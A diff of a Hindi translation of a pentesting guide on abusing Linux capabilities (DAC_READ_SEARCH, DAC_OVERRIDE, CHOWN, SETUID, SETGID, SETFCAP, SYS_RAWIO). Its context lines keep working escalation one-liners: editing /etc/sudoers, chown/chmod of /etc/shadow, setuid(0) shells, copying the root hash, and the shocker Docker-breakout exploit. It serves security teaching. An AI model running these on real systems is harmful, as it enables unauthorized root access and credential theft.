@@ -843,11 +843,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-पिछले आउटपुट में आप देख सकते हैं कि **DAC_READ_SEARCH** capability enabled है। यह DAC read/search checks को bypass करती है और `open_by_handle_at(2)` की अनुमति देती है; यह अपने आप में process-debugging capability नहीं है।<sup>[[14]](#references)</sup>
+पिछले आउटपुट में आप देख सकते हैं कि **DAC_READ_SEARCH** क्षमता सक्षम है। यह DAC पढ़ने/खोजने की जाँचों को बायपास करती है और `open_by_handle_at(2)` की अनुमति देती है; यह अपने-आप में प्रक्रिया-डिबगिंग की क्षमता नहीं है।<sup>[[14]](#references)</sup>
 
-आप [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3) में जान सकते हैं कि निम्न exploit कैसे काम करता है। संक्षेप में, **CAP_DAC_READ_SEARCH** बिना permission checks के file system में आगे बढ़ने देती है और `open_by_handle_at(2)` की अनुमति देती है; जब संबंधित namespaces और mounts तक पहुँचा जा सकता हो, तो इससे दूसरी processes द्वारा खोली गई files उजागर हो सकती हैं।<sup>[[13]](#references)[[14]](#references)</sup>
+आप जान सकते हैं कि निम्नलिखित एक्सप्लॉइट कैसे काम करता है [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3) में, लेकिन संक्षेप में, **CAP_DAC_READ_SEARCH** बिना अनुमति-जाँच के फ़ाइल सिस्टम में नेविगेट करने देती है और `open_by_handle_at(2)` की अनुमति देती है; संबंधित नेमस्पेस और माउंट उपलब्ध होने पर इससे अन्य प्रक्रियाओं द्वारा खोली गई फ़ाइलें उजागर हो सकती हैं।<sup>[[13]](#references)[[14]](#references)</sup>
 
-इन permissions का दुरुपयोग करके host से files पढ़ने वाला मूल exploit यहाँ है: [http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c); आगे इसका **modified version दिया गया है, जिसमें पढ़ी जाने वाली file को पहले argument के रूप में दिया जा सकता है और परिणाम को file में dump किया जा सकता है**।<sup>[[12]](#references)</sup>
+होस्ट से फ़ाइलें पढ़ने के लिए इन अनुमतियों का दुरुपयोग करने वाला मूल एक्सप्लॉइट यहाँ मिल सकता है: [http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c); इसके बाद दिया गया **संशोधित संस्करण आपको पढ़ी जाने वाली फ़ाइल को पहले आर्ग्युमेंट के रूप में देने और परिणाम को फ़ाइल में लिखने देता है**।<sup>[[12]](#references)</sup>
 
 ```c
 #include <stdio.h>
@@ -1000,22 +1000,22 @@ int main(int argc,char* argv[] )
 ```
 
 > [!WARNING]
-> exploit को host पर mount की गई किसी चीज़ का pointer ढूँढ़ना होगा। मूल exploit में `/.dockerinit` फ़ाइल का इस्तेमाल किया गया था और इस modified version में `/etc/hostname` का इस्तेमाल होता है। अगर exploit काम नहीं कर रहा है, तो शायद आपको कोई दूसरी फ़ाइल सेट करनी होगी। Host पर mount की गई फ़ाइल ढूँढ़ने के लिए `mount` command चलाएँ:
+> एक्सप्लॉइट को होस्ट पर माउंट की गई किसी चीज़ का पॉइंटर ढूँढ़ना होता है। मूल एक्सप्लॉइट में /.dockerinit फ़ाइल का उपयोग किया गया था और इस संशोधित संस्करण में /etc/hostname का उपयोग होता है। यदि एक्सप्लॉइट काम नहीं कर रहा है, तो शायद आपको कोई दूसरी फ़ाइल सेट करनी होगी। होस्ट पर माउंट की गई फ़ाइल ढूँढ़ने के लिए बस mount कमांड चलाएँ:
 
-![CAP SYS MODULE - CAP DAC READ SEARCH: exploit को host पर mount की गई किसी चीज़ का pointer ढूँढ़ना होगा। मूल exploit में /.dockerinit फ़ाइल का इस्तेमाल किया गया था और इस modified version में...](<../../images/image (407) (1).png>)
+![CAP SYS MODULE - CAP DAC READ SEARCH: एक्सप्लॉइट को होस्ट पर माउंट की गई किसी चीज़ का पॉइंटर ढूँढ़ना होता है। मूल एक्सप्लॉइट में /.dockerinit फ़ाइल का उपयोग किया गया था और इस संशोधित संस्करण में ... का उपयोग होता है](<../../images/image (407) (1).png>)
 
-**इस technique का code "Abusing DAC_READ_SEARCH Capability" की laboratory से copy किया गया था:** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
+**इस तकनीक का कोड "Abusing DAC_READ_SEARCH Capability" लैब से कॉपी किया गया था** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com)।<sup>[[1]](#references)</sup>
 
 
 ## CAP_DAC_OVERRIDE
 
-**यह capability फ़ाइलों को पढ़ने और लिखने की permission जाँचों तथा ज़्यादातर execute जाँचों को bypass करती है**; किसी regular file को execute करने के लिए अब भी कम-से-कम एक execute bit सेट होना ज़रूरी है। यह read-only mount, immutable state या LSM denial को bypass नहीं करती।<sup>[[14]](#references)</sup>
+**यह क्षमता फ़ाइल पढ़ने और लिखने की अनुमति-जाँचों तथा अधिकांश निष्पादन-जाँचों को बायपास करती है**; सामान्य फ़ाइल चलाने के लिए अब भी कम-से-कम एक निष्पादन बिट सेट होना ज़रूरी है। यह केवल-पढ़ने के लिए माउंट, अपरिवर्तनीय स्थिति या LSM द्वारा अस्वीकृति को निष्प्रभावी नहीं करती।<sup>[[14]](#references)</sup>
 
-ऐसी फ़ाइलें ढूँढ़ें जो किसी privileged group की membership के ज़रिए readable या writable हो जाती हैं; उपयोगी targets, target के ownership और mode bits पर निर्भर करते हैं।<sup>[[14]](#references)</sup>
+ऐसी फ़ाइलें ढूँढ़ें जिन्हें किसी विशेषाधिकार-प्राप्त समूह की सदस्यता के कारण पढ़ा या लिखा जा सकता है; उपयोगी लक्ष्य, लक्ष्य फ़ाइल के स्वामित्व और मोड बिट्स पर निर्भर करते हैं।<sup>[[14]](#references)</sup>
 
-**binary का उदाहरण**
+**बाइनरी के साथ उदाहरण**
 
-इस उदाहरण में vim के पास यह capability है, इसलिए आप _passwd_, _sudoers_ या _shadow_ जैसी कोई भी फ़ाइल modify कर सकते हैं:
+इस उदाहरण में vim के पास यह क्षमता है, इसलिए आप _passwd_, _sudoers_ या _shadow_ जैसी कोई भी फ़ाइल संशोधित कर सकते हैं:
 
 ```bash
 getcap -r / 2>/dev/null
@@ -1024,9 +1024,9 @@ getcap -r / 2>/dev/null
 vim /etc/sudoers #To overwrite it
 ```
 
-**Binary 2 के साथ उदाहरण**
+**बाइनरी 2 के साथ उदाहरण**
 
-इस उदाहरण में **`python`** binary के पास यह capability होगी। आप किसी भी file को overwrite करने के लिए python का उपयोग कर सकते हैं:
+इस उदाहरण में **`python`** बाइनरी के पास यह क्षमता होगी। आप किसी भी फ़ाइल को बदलने के लिए Python का उपयोग कर सकते हैं:
 
 ```python
 file=open("/etc/sudoers","a")
@@ -1034,12 +1034,12 @@ file.write("yourusername ALL=(ALL) NOPASSWD:ALL")
 file.close()
 ```
 
-**environment + CAP_DAC_READ_SEARCH के साथ उदाहरण (Docker breakout)**
+**पर्यावरण + CAP_DAC_READ_SEARCH के साथ उदाहरण (Docker breakout)**
 
-`CAP_DAC_READ_SEARCH` `open_by_handle_at(2)` की अनुमति देता है, लेकिन write permission checks को **bypass** नहीं करता। Resolved handle के ज़रिए लिखने के लिए, इसके अतिरिक्त process के effective filesystem UID/GID या ACL के अनुसार write access, या `CAP_DAC_OVERRIDE` की आवश्यकता होती है। Host से संबंधित filesystem reference, supported file handles, writable mount, और runtime/LSM policy को भी इस operation की अनुमति देनी होगी। Effective capabilities और identity जाँचें; अकेले किसी भी capability से यह साबित नहीं होता कि host पर कोई target writable है। [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) और [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html) देखें।<sup>[[14]](#references)[[26]](#references)</sup>
+`CAP_DAC_READ_SEARCH` `open_by_handle_at(2)` की अनुमति देता है, लेकिन यह लिखने की अनुमति-जाँचों को **बायपास नहीं** करता। समाधान किए गए हैंडल के ज़रिए लिखने के लिए प्रक्रिया के प्रभावी फ़ाइल-सिस्टम UID/GID या ACL के अनुसार लिखने की पहुँच, अथवा `CAP_DAC_OVERRIDE` भी आवश्यक है। होस्ट से संबंधित फ़ाइल सिस्टम संदर्भ, समर्थित फ़ाइल हैंडल, लिखने योग्य माउंट और रनटाइम/LSM नीति को भी इस कार्रवाई की अनुमति देनी चाहिए। प्रभावी क्षमताओं और पहचान की जाँच करें; इनमें से कोई भी क्षमता अकेले यह साबित नहीं करती कि होस्ट पर लक्ष्य लिखने योग्य है। [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) और [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html) देखें।<sup>[[14]](#references)[[26]](#references)</sup>
 
-सबसे पहले, पिछले section को पढ़ें जो host की [**arbitrary files पढ़ने के लिए DAC_READ_SEARCH capability का दुरुपयोग करता है**](linux-capabilities.md#cap_dac_read_search), और exploit को **compile** करें।\
-नीचे दिया गया historical sample, resolved file को `O_RDWR` के साथ खोलने की कोशिश करता है; यह तभी सफल होता है जब ऊपर बताई गई filesystem और write-permission संबंधी शर्तें पूरी हों:
+सबसे पहले पिछला अनुभाग पढ़ें, जो होस्ट की मनमानी फ़ाइलें पढ़ने के लिए [**DAC_READ_SEARCH क्षमता का दुरुपयोग करता है**](linux-capabilities.md#cap_dac_read_search), और एक्सप्लॉइट **कम्पाइल** करें।\
+यह ऐतिहासिक नमूना किसी हल की गई फ़ाइल को `O_RDWR` के साथ खोलने का प्रयास करता है; यह तभी सफल होता है जब पहले बताई गई फ़ाइल सिस्टम और लिखने की अनुमति संबंधी शर्तें पूरी हों:
 
 ```c
 #include <stdio.h>
@@ -1180,23 +1180,23 @@ int main(int argc, char * argv[]) {
 }
 ```
 
-Docker container से **escape** करने के लिए, आप host से `/etc/shadow` और `/etc/passwd` फ़ाइलें **download** कर सकते हैं, उनमें एक **नया user जोड़** सकते हैं और उन्हें overwrite करने के लिए **`shocker_write`** का उपयोग कर सकते हैं। फिर **ssh** के ज़रिए **access** करें।
+Docker कंटेनर से बाहर निकलने के लिए, आप होस्ट से `/etc/shadow` और `/etc/passwd` फ़ाइलें **डाउनलोड** कर सकते हैं, उनमें एक **नया उपयोगकर्ता** **जोड़** सकते हैं, और उन्हें अधिलेखित करने के लिए **`shocker_write`** का उपयोग कर सकते हैं। फिर, **ssh** के ज़रिए **पहुँचें**।
 
-**इस technique का code, "Abusing DAC_OVERRIDE Capability" प्रयोगशाला से कॉपी किया गया था, जो** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com) **पर उपलब्ध है।**<sup>[[1]](#references)</sup>
+**इस तकनीक का कोड "Abusing DAC_OVERRIDE Capability" प्रयोगशाला से कॉपी किया गया था, जो** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com) में है।<sup>[[1]](#references)</sup>
 
 ## CAP_CHOWN
 
-**यह capability किसी process को फ़ाइलों का ownership बदलने की अनुमति देती है।**<sup>[[14]](#references)</sup>
+**यह क्षमता किसी प्रक्रिया को फ़ाइलों का स्वामित्व बदलने देती है**।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-मान लें कि **`python`** binary के पास यह capability है; आप **`shadow`** जैसी फ़ाइल का owner बदल सकते हैं, फिर अन्य permissions अनुमति दें तो उस access का उपयोग करके इसे modify कर सकते हैं:
+मान लें कि **`python`** बाइनरी में यह क्षमता है; आप **`shadow`** जैसी फ़ाइल का स्वामी बदल सकते हैं, फिर अन्य अनुमतियाँ अनुमति दें तो मिली हुई पहुँच का उपयोग उसे संशोधित करने के लिए कर सकते हैं:
 
 ```bash
 python -c 'import os;os.chown("/etc/shadow",1000,1000)'
 ```
 
-या **`ruby`** binary के पास यह capability होने पर:
+या ऐसी क्षमता वाली **`ruby`** बाइनरी के साथ:
 
 ```bash
 ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
@@ -1204,11 +1204,11 @@ ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
 
 ## CAP_FOWNER
 
-**यह capability कई file operations के लिए ownership checks को bypass करती है, जिनमें permissions बदलना भी शामिल है**।<sup>[[14]](#references)</sup>
+**यह क्षमता कई फ़ाइल कार्रवाइयों में स्वामित्व की जाँच को बायपास करती है, जिनमें अनुमतियाँ बदलना भी शामिल है**।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-यदि python में यह capability है, तो आप shadow file की permissions बदल सकते हैं, **root password बदल सकते हैं**, और privileges escalate कर सकते हैं:
+अगर python में यह क्षमता है, तो आप shadow फ़ाइल की अनुमतियाँ बदल सकते हैं, **root का पासवर्ड बदल** सकते हैं और विशेषाधिकार बढ़ा सकते हैं:
 
 ```bash
 python -c 'import os; os.chmod("/etc/shadow", 0o666)'
@@ -1216,11 +1216,11 @@ python -c 'import os; os.chmod("/etc/shadow", 0o666)'
 
 ### CAP_SETUID
 
-**यह capability किसी process को kernel द्वारा लागू credential और capability नियमों के अधीन, अपना effective user ID बदलने की अनुमति देती है**।<sup>[[14]](#references)</sup>
+**यह क्षमता किसी प्रक्रिया को अपनी प्रभावी उपयोगकर्ता ID बदलने देती है, जो कर्नेल द्वारा लागू किए गए क्रेडेंशियल और क्षमता नियमों के अधीन है**।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-अगर python के पास यह **capability** है, तो आप इसका बहुत आसानी से दुरुपयोग करके root तक privileges escalate कर सकते हैं:
+अगर python में यह **क्षमता** है, तो आप विशेषाधिकारों को root तक बढ़ाने के लिए इसका आसानी से दुरुपयोग कर सकते हैं:
 
 ```python
 import os
@@ -1239,17 +1239,17 @@ os.setuid(0)
 os.system("/bin/bash")
 ```
 
-एक **custom** executable के लिए जिसमें effective `CAP_SETUID` है, केवल यह मानने के बजाय कि capability से shell मिल जाएगा, reachable code path की जाँच करें। [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html) को *format string* के रूप में दिया गया caller-controlled text process memory को उजागर या बदल सकता है; उपयोगी privilege transition फिर भी एक vulnerable call, controllable input और `setuid(0)` के बाद होने वाली कार्रवाई पर निर्भर करता है। यदि वह कार्रवाई किसी external helper को नाम से launch करती है, तो launch के समय effective identity, वास्तविक `PATH`, और क्या पहले खोजी जाने वाली कोई directory caller के लिए writable और traversable है—इन सबकी जाँच करें। अप्रभावी file capability, `no_new_privs`, fixed trusted helper path, या unreachable branch से नतीजा बदल जाता है। Binary या उपलब्ध source की offline समीक्षा करें; routine enumeration के दौरान किसी संदिग्ध privileged helper को invoke न करें।
+प्रभावी `CAP_SETUID` वाले किसी **कस्टम** एक्ज़ीक्यूटेबल के लिए, यह न मानें कि केवल क्षमता से शेल मिल जाता है; इसके बजाय, उपलब्ध कोड-पथ की जाँच करें। [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html) को *फ़ॉर्मैट स्ट्रिंग* के रूप में दिया गया कॉलर-नियंत्रित टेक्स्ट प्रक्रिया की मेमोरी उजागर या बदल सकता है; फिर भी, विशेषाधिकारों में उपयोगी बदलाव किसी असुरक्षित कॉल, नियंत्रित इनपुट और `setuid(0)` के बाद की कार्रवाई पर निर्भर करता है। यदि वह कार्रवाई नाम से कोई बाहरी सहायक प्रोग्राम चलाती है, तो लॉन्च के समय प्रभावी पहचान, वास्तविक `PATH`, और यह जाँचें कि पहले खोजी जाने वाली कोई डायरेक्टरी कॉलर के लिए लिखने योग्य और उसमें जाने योग्य है या नहीं। अप्रभावी फ़ाइल क्षमता, `no_new_privs`, किसी तय विश्वसनीय सहायक प्रोग्राम का पथ, या अप्राप्य कोड शाखा नतीजा बदल देती है। बाइनरी या उपलब्ध सोर्स को ऑफ़लाइन जाँचें; नियमित निरीक्षण के दौरान किसी संदिग्ध विशेषाधिकार-युक्त सहायक प्रोग्राम को न चलाएँ।
 
 ## CAP_SETGID
 
-**यह capability process को अपना effective group ID बदलने देती है, kernel द्वारा लागू credential और capability नियमों के अधीन**।<sup>[[14]](#references)</sup>
+**यह क्षमता किसी प्रक्रिया को अपनी प्रभावी समूह ID बदलने देती है, जो कर्नेल द्वारा लागू किए गए क्रेडेंशियल और क्षमता नियमों के अधीन है**।<sup>[[14]](#references)</sup>
 
-ऐसी बहुत-सी files हैं जिन्हें आप **privileges escalate करने के लिए overwrite कर सकते हैं;** [**आप यहाँ से विचार ले सकते हैं**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges)।
+ऐसी कई फ़ाइलें हैं जिन्हें आप **विशेषाधिकार बढ़ाने के लिए ओवरराइट कर सकते हैं,** [**यहाँ से विचार ले सकते हैं**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges)।
 
-**Binary का उदाहरण**
+**बाइनरी का उदाहरण**
 
-इस मामले में आपको उन रोचक files की तलाश करनी चाहिए जिन्हें कोई group पढ़ सकता है, क्योंकि आप किसी भी group का रूप धारण कर सकते हैं:
+इस मामले में आपको ऐसी दिलचस्प फ़ाइलें ढूँढ़नी चाहिए जिन्हें कोई समूह पढ़ सकता हो, क्योंकि आप किसी भी समूह का रूप धारण कर सकते हैं:
 
 ```bash
 #Find every file writable by a group
@@ -1260,7 +1260,7 @@ find /etc -maxdepth 1 -perm /g=w -exec ls -lLd {} \; 2>/dev/null
 find /etc -maxdepth 1 -perm /g=r -exec ls -lLd {} \; 2>/dev/null
 ```
 
-एक ऐसी फ़ाइल खोज लेने के बाद जिसका विशेषाधिकार बढ़ाने के लिए (पढ़कर या लिखकर) दुरुपयोग किया जा सकता है, आप **रोचक समूह का रूप धारण करके shell प्राप्त कर सकते हैं**:
+विशेषाधिकार बढ़ाने के लिए जिस फ़ाइल का दुरुपयोग (पढ़कर या लिखकर) किया जा सकता है, उसे ढूँढ़ लेने के बाद आप यह कमांड चलाकर **दिलचस्प समूह का रूप धारण करते हुए शेल प्राप्त कर सकते हैं** :
 
 ```python
 import os
@@ -1268,19 +1268,19 @@ os.setgid(42)
 os.system("/bin/bash")
 ```
 
-इस मामले में `shadow` group का प्रतिरूपण किया गया था, इसलिए आप फ़ाइल `/etc/shadow` पढ़ सकते हैं:
+इस मामले में shadow समूह का रूप धारण किया गया, इसलिए आप `/etc/shadow` फ़ाइल पढ़ सकते हैं:
 
 ```bash
 cat /etc/shadow
 ```
 
-### संयुक्त chain: CAP_SETGID + CAP_CHOWN
+### <span class="translation-source-anchor" id="combined-chain-cap_setgid--cap_chown"></span>संयुक्त श्रृंखला: CAP_SETGID + CAP_CHOWN
 
-जब दोनों capabilities एक ही helper में उपलब्ध हों, तो एक व्यावहारिक chain यह है:
+जब दोनों क्षमताएँ एक ही हेल्पर में उपलब्ध हों, तो एक व्यावहारिक तरीका यह है:
 
-1. EGID को `shadow` (या किसी अन्य privileged group) पर स्विच करें।
-2. `/etc/shadow` पर `chown` का उपयोग करके group `shadow` को बनाए रखते हुए अपना UID सेट करें।
-3. target hash पढ़ें और crack/pivot करें।
+1. EGID को `shadow` (या किसी अन्य विशेषाधिकार-प्राप्त समूह) पर स्विच करें।
+2. `/etc/shadow` पर `chown` का उपयोग करके अपना UID सेट करें और समूह `shadow` बनाए रखें।
+3. लक्ष्य हैश पढ़ें और उसे क्रैक करें या आगे बढ़ने के लिए उसका उपयोग करें।
 
 ```python
 import os
@@ -1294,17 +1294,17 @@ os.chown("/etc/shadow", LAB_UID, SHADOW_GID)
 os.system("grep '^root:' /etc/shadow > /tmp/root.hash")
 ```
 
-इससे सीधे पूर्ण root की आवश्यकता नहीं पड़ती और credential reuse के ज़रिए pivot करने के लिए यह आमतौर पर पर्याप्त होता है।
+इससे सीधे पूर्ण root पहुँच की आवश्यकता नहीं पड़ती और क्रेडेंशियल के दोबारा उपयोग के ज़रिए आगे बढ़ने के लिए आमतौर पर इतना पर्याप्त होता है।
 
-अगर **docker** इंस्टॉल है, तो आप **docker group** का **impersonate** कर सकते हैं और [**docker socket** से communicate करके privileges escalate](#writable-docker-socket) कर सकते हैं।
+यदि **docker** इंस्टॉल है, तो आप **रूप धारण** करके **docker समूह** के सदस्य बन सकते हैं और उसका दुरुपयोग करके [**docker सॉकेट** से संचार कर विशेषाधिकार बढ़ा सकते हैं](#writable-docker-socket)।
 
 ## CAP_SETFCAP
 
-**यह capability किसी process को file capabilities सेट करने की अनुमति देती है**।<sup>[[14]](#references)</sup>
+**यह क्षमता किसी प्रक्रिया को फ़ाइल क्षमताएँ सेट करने देती है**।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-अगर python में यह **capability** है, तो आप root तक privileges escalate करने के लिए इसका बहुत आसानी से दुरुपयोग कर सकते हैं:
+यदि python में यह **क्षमता** है, तो आप विशेषाधिकार बढ़ाकर root बनने के लिए इसका बहुत आसानी से दुरुपयोग कर सकते हैं:
 
 ```python:setcapability.py
 import ctypes, sys
@@ -1334,14 +1334,14 @@ python setcapability.py /usr/bin/python2.7
 ```
 
 > [!WARNING]
-> नई लिखी गई file capability set, पिछले set की जगह ले लेती है; यदि इसके बाद helper को केवल नई capabilities के साथ execute किया जाता है, तो संभव है कि वह किसी दूसरी file को update करने के लिए `CAP_SETFCAP` अपने पास न रखे।<sup>[[14]](#references)[[25]](#references)</sup>
+> नई लिखी गई फ़ाइल की क्षमता-सेट, पिछली सेट को बदल देती है; यदि इसके बाद हेल्पर को केवल नई क्षमताओं के साथ चलाया जाए, तो दूसरी फ़ाइल को अपडेट करने के लिए उसमें `CAP_SETFCAP` क्षमता अब नहीं रह सकती।<sup>[[14]](#references)[[25]](#references)</sup>
 
-एक बार आपके पास [SETUID capability](linux-capabilities.md#cap_setuid) हो जाए, तो privileges escalate करने का तरीका देखने के लिए उसके section पर जा सकते हैं।
+[SETUID क्षमता](linux-capabilities.md#cap_setuid) मिल जाने के बाद, विशेषाधिकार बढ़ाने का तरीका देखने के लिए उसके अनुभाग पर जाएँ।
 
-**environment के साथ उदाहरण (Docker breakout)**
+**वातावरण का उदाहरण (Docker से बाहर निकलना)**
 
-Docker के documented default capability set में **CAP_SETFCAP** शामिल है, लेकिन वास्तविक set runtime configuration पर निर्भर करता है।<sup>[[19]](#references)</sup>
-आप process capabilities को इस तरह inspect कर सकते हैं:
+Docker के दस्तावेज़ों में डिफ़ॉल्ट क्षमता-सेट में **CAP_SETFCAP** शामिल है, लेकिन वास्तविक सेट रनटाइम कॉन्फ़िगरेशन पर निर्भर करता है।<sup>[[19]](#references)</sup>
+आप इस कमांड से प्रक्रिया की क्षमताएँ देख सकते हैं:
 
 ```bash
 cat /proc/`pidof bash`/status | grep Cap
@@ -1355,7 +1355,7 @@ capsh --decode=00000000a80425fb
 0x00000000a80425fb=cap_chown,cap_dac_override,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_net_bind_service,cap_net_raw,cap_sys_chroot,cap_mknod,cap_audit_write,cap_setfcap
 ```
 
-यह capability file capabilities लिखने की अनुमति देती है, लेकिन यह अपने आप में वर्तमान process को वे capabilities नहीं देती और न ही file, bounding-set तथा namespace के उन नियमों को bypass करती है जो file execute होने पर लागू होते हैं।<sup>[[14]](#references)</sup>
+यह क्षमता फ़ाइल की क्षमताएँ लिखने देती है, लेकिन यह अपने आप वर्तमान प्रक्रिया को वे क्षमताएँ नहीं देती और न ही फ़ाइल चलाए जाने पर लागू होने वाले फ़ाइल, बाउंडिंग-सेट तथा नेमस्पेस के नियमों को दरकिनार करती है।<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/gdb
@@ -1367,15 +1367,15 @@ setcap cap_sys_admin,cap_sys_ptrace+eip /usr/bin/gdb
 bash: /usr/bin/gdb: Operation not permitted
 ```
 
-फ़ाइल की permitted capabilities, process के capability bounding set से सीमित होती हैं, और फ़ाइल का effective bit यह नियंत्रित करता है कि फ़ाइल का permitted set, process के effective set में जोड़ा जाए या नहीं। इसी वजह से, किसी फ़ाइल में capabilities जोड़ने से execution के समय अनुरोधित हर capability अपने-आप उपयोग योग्य नहीं हो जाती।<sup>[[14]](#references)</sup>
+फ़ाइल की अनुमत क्षमताएँ प्रक्रिया के क्षमता-बाउंडिंग सेट से सीमित होती हैं, और फ़ाइल का effective बिट यह नियंत्रित करता है कि फ़ाइल का अनुमत सेट प्रक्रिया के effective सेट में जोड़ा जाए या नहीं। इसीलिए किसी फ़ाइल में क्षमताएँ जोड़ने से यह सुनिश्चित नहीं होता कि माँगी गई हर क्षमता निष्पादन के समय उपयोग की जा सकेगी।<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_RAWIO
 
-[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) कई संवेदनशील operations की सुविधा देता है, जिनमें `/dev/mem`, `/dev/kmem` या `/proc/kcore` तक पहुँच, `mmap_min_addr` में बदलाव, `ioperm(2)` और `iopl(2)` system calls तक पहुँच, और विभिन्न disk commands शामिल हैं। इस capability के ज़रिए `FIBMAP ioctl(2)` भी सक्षम होता है, जिससे [अतीत में](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html) समस्याएँ पैदा हुई हैं। man page के अनुसार, यह capability रखने वाले को अन्य devices पर device-specific operations की एक श्रृंखला करने की भी अनुमति देता है।<sup>[[14]](#references)</sup>
+[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) कई संवेदनशील कार्रवाइयाँ करने देता है, जिनमें `/dev/mem`, `/dev/kmem` या `/proc/kcore` तक पहुँच, `mmap_min_addr` में बदलाव, `ioperm(2)` और `iopl(2)` सिस्टम कॉल तक पहुँच, और डिस्क से जुड़े विभिन्न कमांड शामिल हैं। `FIBMAP ioctl(2)` भी इस क्षमता के ज़रिए सक्षम होता है, जिससे [अतीत में](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html) समस्याएँ पैदा हुई हैं। मैन पेज के अनुसार, यह धारक को अन्य डिवाइसों पर डिवाइस-विशिष्ट कई तरह के संचालन करने की अनुमति भी देता है।<sup>[[14]](#references)</sup>
 
-यह **privilege escalation** और **Docker breakout** के लिए उपयोगी हो सकता है।<sup>[[14]](#references)</sup>
+यह **विशेषाधिकार-वृद्धि** और **Docker से कंटेनर-बाहरी पहुँच** के लिए उपयोगी हो सकता है।<sup>[[14]](#references)</sup>
 
-यह capability अकेले कोई उपयोगी interface उपलब्ध नहीं कराती। Container breakout के लिए इसके अतिरिक्त किसी accessible host device या resource, device-cgroup और filesystem permissions, तथा hardware और kernel के अनुरूप किसी technique की आवश्यकता होती है। सख्त `/dev/mem` नीतियाँ, kernel lockdown, virtualization, seccomp और LSM नीतियाँ आम तौर पर generic paths को हटा देती हैं। पहले capability और exposure की पुष्टि करें:
+यह क्षमता अकेले कोई उपयोगी इंटरफ़ेस उपलब्ध नहीं कराती। कंटेनर से बाहर निकलने के लिए किसी सुलभ होस्ट डिवाइस या संसाधन, डिवाइस-cgroup और फ़ाइल सिस्टम की अनुमति, तथा हार्डवेयर और कर्नेल-विशिष्ट तकनीक की भी आवश्यकता होती है। सख्त `/dev/mem` नीतियाँ, कर्नेल लॉकडाउन, वर्चुअलाइज़ेशन, seccomp और LSM नीतियाँ आम तौर पर सामान्य रास्तों को बंद कर देती हैं। पहले क्षमता और उसकी उपलब्धता की जाँच करें:
 
 ```bash
 capsh --print | grep cap_sys_rawio
@@ -1383,7 +1383,7 @@ ls -l /dev/mem /dev/port 2>/dev/null
 find /sys/bus/pci/devices -maxdepth 2 -name 'resource*' -ls 2>/dev/null
 ```
 
-यदि `/dev/mem` स्वीकृत इंटरफ़ेस है, तो एक डिस्पोज़ेबल लैब उस लैब के hardware map से चुनी गई रेंज को पढ़कर और उसका hash बनाकर सीमाओं के पार node-memory disclosure प्रदर्शित कर सकती है:
+यदि `/dev/mem` स्वीकृत इंटरफ़ेस है, तो एक अस्थायी लैब में उस लैब के हार्डवेयर मैप से चुनी गई सीमा को पढ़कर और उसका हैश बनाकर सीमाओं के पार नोड-मेमोरी के खुलासे का प्रदर्शन किया जा सकता है:
 
 ```bash
 approved_physical_address=<lab-provided-decimal-address>
@@ -1395,15 +1395,15 @@ sha256sum /tmp/ht-rawio-proof.bin
 rm /tmp/ht-rawio-proof.bin
 ```
 
-रेंज का अनुमान न लगाएँ: कुछ MMIO regions को पढ़ने से side effects हो सकते हैं, और एक platform पर मान्य address दूसरे platform पर hardware या kernel memory को नियंत्रित कर सकता है। Kernel memory में बदलाव या device control के लिए स्वीकृत, platform-specific proof आवश्यक है; raw-write का कोई सुरक्षित सार्वभौमिक उदाहरण नहीं है।
+सीमा का अंदाज़ा न लगाएँ: कुछ MMIO क्षेत्रों को पढ़ने से दुष्प्रभाव हो सकते हैं, और एक प्लेटफ़ॉर्म पर वैध पता दूसरे पर हार्डवेयर या कर्नेल मेमोरी को नियंत्रित कर सकता है। कर्नेल मेमोरी में बदलाव या डिवाइस को नियंत्रित करने के लिए स्वीकृत, प्लेटफ़ॉर्म-विशिष्ट प्रमाण आवश्यक है; कच्चे डेटा को सीधे लिखने का कोई सार्वभौमिक सुरक्षित उदाहरण नहीं है।
 
 ## CAP_KILL
 
-**यह capability, kernel द्वारा निर्धारित मामलों में processes को signals भेजने की permission checks को bypass करती है**.<sup>[[14]](#references)</sup>
+**कर्नेल द्वारा निर्धारित परिस्थितियों में, यह क्षमता प्रक्रियाओं को सिग्नल भेजने के अनुमति-जाँच नियमों को दरकिनार करती है**।<sup>[[14]](#references)</sup>
 
